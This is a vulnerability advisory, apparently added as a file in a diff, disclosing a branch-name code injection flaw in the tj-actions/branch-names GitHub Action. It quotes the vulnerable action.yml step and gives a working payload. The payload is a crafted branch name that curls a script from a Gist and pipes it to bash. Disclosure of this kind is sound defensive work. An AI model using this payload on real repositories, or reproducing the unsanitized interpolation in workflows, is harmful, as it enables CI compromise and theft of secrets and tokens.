@@ -1,0 +1,30 @@
+tj-actions/branch-names's Improper Sanitization of Branch Name Leads to Arbitrary Code Injection
+
+### Summary
+
+The `tj-actions/branch-names` GitHub Actions references the `github.event.pull_request.head.ref` and `github.head_ref` context variables within a GitHub Actions `run` step. The head ref variable is the branch name and can be used to execute arbitrary code using a specially crafted branch name.
+
+### Details 
+
+The vulnerable code is within the `action.yml` file the `run` step references the value directly, instead of a sanitized variable.
+
+```yml
+runs:
+  using: "composite"
+  steps:
+    - id: branch
+      run: |
+        # "Set branch names..."
+        if [[ "${{ github.ref }}" != "refs/tags/"* ]]; then
+          BASE_REF=$(printf "%q" "${{ github.event.pull_request.base.ref || github.base_ref }}")
+          HEAD_REF=$(printf "%q" "${{ github.event.pull_request.head.ref || github.head_ref }}")
+          REF=$(printf "%q" "${{ github.ref }}")
+```
+
+An attacker can use a branch name to inject arbitrary code, for example: `Test")${IFS}&&${IFS}{curl,-sSfL,gist.githubusercontent.com/RampagingSloth/72511291630c7f95f0d8ffabb3c80fbf/raw/inject.sh}${IFS}|${IFS}bash&&echo${IFS}$("foo` will download and run a script from a Gist. This allows an attacker to inject a payload of arbitrary complexity.
+
+### Impact
+An attacker can use this vulnerability to steal secrets from or abuse `GITHUB_TOKEN` permissions.
+
+### Reference
+- https://securitylab.github.com/research/github-actions-untrusted-input
